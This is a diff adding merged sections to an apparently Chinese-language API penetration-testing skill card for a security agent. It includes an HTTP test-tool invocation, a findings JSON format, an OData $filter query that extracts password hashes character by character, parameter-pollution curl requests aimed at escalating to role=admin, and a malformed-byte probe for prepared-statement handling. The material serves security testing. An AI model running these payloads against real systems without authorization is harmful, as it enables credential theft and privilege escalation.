@@ -135,6 +135,80 @@ curl -s -H "Authorization: Bearer $TL" "$T/admin/v1/sys_config" | grep -o '<COLL
 
 判据：能保存 + 回读生效 + `<COLLAB>` 真收到通知 = 低权票可劫持资金/订单通知（高危）；只保存不生效 = `bfla-hint`。只改测试通道，不改商户真配置，测完改回并回读。
 
+### 补充：api-agent 的可执行细节
+
+> 源卡 `hermes-skills/security/api-agent/SKILL.md`（24021 B）已并入本卡；以下是从该卡命令面提炼的可执行细节。
+
+**HTTP 发包工具（强制）**
+
+```bash
+python {SKILL_ROOT}/scripts/http_test.py --url "<URL>" --method <METHOD> \
+  --data '<PAYLOAD>' --headers '{"Key":"Val"}' --cookies "<COOKIE>" \
+  --response-filter '<REGEX>' --response-filter-mode line \
+  --response-max-lines 80 --show-command --show-summary --include-headers
+```
+
+**输出格式**
+
+```json
+{
+  "agent": "api-agent",
+  "coverage": ["broken_access_control", "idor", "sqli", "unknown", "information_disclosure"],
+  "checked_endpoints": 56,
+  "findings": [
+    {
+      "vuln_id": "API-001",
+      "title": "敏感文件暴露 /.git/ - 完整Git仓库目录公开可访问",
+      "type": "information_disclosure",
+      "type_zh": "信息泄露",
+      "severity": "critical",
+      "confidence": "confirmed",
+```
+
+### 补充：hunt-api 的可执行细节
+
+> 源卡 `hermes-skills/security/hunt-api/SKILL.md`（14968 B）已并入本卡；以下是从该卡命令面提炼的可执行细节。
+
+**Deadends**
+
+```bash
+Append: - [ ] API on <host> <endpoint> -- BOLA/BFLA/mass-assign all enforced;
+              extra fields ignored; JWT validated; introspection off
+```
+
+### 补充：hunt-api-misconfig 的可执行细节
+
+> 源卡 `hermes-skills/security/hunt-api-misconfig/SKILL.md`（25538 B）已并入本卡；以下是从该卡命令面提炼的可执行细节。
+
+**OData $filter / $select / $expand WAF-Blacklist Bypass (2024-2026 surface)**
+
+```bash
+GET /_api/data/contacts?$filter=startswith(adx_identity_passwordhash,'a')
+GET /_api/data/contacts?$filter=startswith(adx_identity_passwordhash,'aa')
+```
+
+**API Parameter Pollution**
+
+```bash
+# Duplicate params — server may accept first, last, or concatenate:
+curl --max-time 30 --connect-timeout 10 "https://target.com/api/users?id=1&id=2&id=3"
+curl --max-time 30 --connect-timeout 10 "https://target.com/api/users?id=1&id=2&role=user&role=admin"
+# Test different separators:
+curl --max-time 30 --connect-timeout 10 "https://target.com/api/users?id=1&id=2"  # standard
+curl --max-time 30 --connect-timeout 10 "https://target.com/api/users?id[]=1&id[]=2"  # PHP array syntax
+curl --max-time 30 --connect-timeout 10 "https://target.com/api/users[?id=1,2]"  # Rails array
+```
+
+**Related Skills & Chains**
+
+```bash
+# Detect emulated prepares: force an invalid multibyte sequence
+curl --max-time 30 --connect-timeout 10 -sk -X POST "https://target.com/api/checkout" \
+  -H "Content-Type: application/json" \
+  -d '{"product_id":101,"notes":"alice\x99"}'
+# If server returns 502/connection-reset instead of 400 → likely emulated prepares crash
+```
+
 ## 四、升级路径
 
 | 拿到什么 | 下一步 | 交给哪张卡 |
